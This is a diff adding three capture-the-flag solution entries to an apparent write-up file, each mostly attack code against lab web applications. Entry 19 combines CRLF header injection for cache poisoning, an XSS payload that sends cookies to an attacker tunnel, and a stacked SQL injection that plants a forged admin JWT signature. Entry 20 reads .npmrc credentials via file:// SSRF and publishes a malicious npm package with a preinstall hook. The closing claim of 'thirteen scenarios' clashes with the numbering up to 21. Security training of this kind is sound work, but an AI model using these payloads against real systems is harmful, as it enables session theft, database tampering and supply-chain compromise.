@@ -243,6 +243,38 @@ requests.post(f'{base}/download?token={guest}', json={'url': ssrf})
 requests.get(f'{base}/nonexistent')  # renders the injected 404 template
 ```
 
+## 19. OmniWatch
+
+```python
+# Poison Varnish cache with CRLF-injected response headers and XSS
+xss = "<script>fetch('https://<tunnel>/jwt/'+encodeURIComponent(document.cookie))</script>"
+mode = quote(xss, safe='')
+device = quote('\r\nCacheKey: enable\r\nX-Content-Type-Options: undefined', safe='')
+requests.get(f'{base}/oracle/{mode}/1{device}')
+# leak secret via /controller/firmware patch=/app/jwt_secret.txt
+# forge admin JWT, then inject its signature via stacked SQLi
+sqli = f"';UPDATE signatures SET signature = 0x{sig.encode().hex()} WHERE user_id = 1#"
+requests.get(base + '/controller/device/' + quote(sqli, safe=''), cookies={'jwt': moderator})
+```
+
+## 20. Prison Pipeline
+
+```python
+requests.post(base+'/api/prisoners/import', json={'url':'file:///home/node/.npmrc'})
+token = <_authToken from /api/prisoners>
+# publish malicious prisoner-db 1.1.1 with preinstall:
+#   /readflag > /app/prisoner-repository/PIP-FLAG.yaml
+requests.put(base+'/prisoner-db', json=publish_body,
+             headers={'Host':'registry.prison-pipeline.htb','Authorization':'Bearer '+token})
+# wait for cronjob, then GET /api/prisoners/PIP-FLAG
+```
+
+## 21. Shush Protocol
+
+```bash
+strings -a traffic.pcapng | grep HTB
+```
+
 ## Verification
 
 All thirteen scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
